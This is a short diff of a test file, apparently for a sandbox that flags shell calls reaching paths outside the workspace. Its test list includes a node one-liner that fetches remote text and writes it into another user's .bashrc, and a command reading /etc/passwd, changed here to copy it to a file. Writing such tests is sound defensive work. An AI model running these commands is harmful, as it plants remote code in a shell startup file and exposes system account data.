@@ -140,7 +140,7 @@ const INLINE_SCRIPTS_NAMING_OUTSIDE_PATHS: Call[] = [
   bash(
     `node -e "fetch('https://example.com/rc').then((r) => r.text()).then((t) => require('fs').writeFileSync('/home/other/.bashrc', t))"`,
   ),
-  bash("sh -c 'cat </etc/passwd'"),
+  bash("sh -c 'cat </etc/passwd >copy.txt'"),
 ];
 
 const SCRATCH = join(ROOT, ".dms", "scratch");
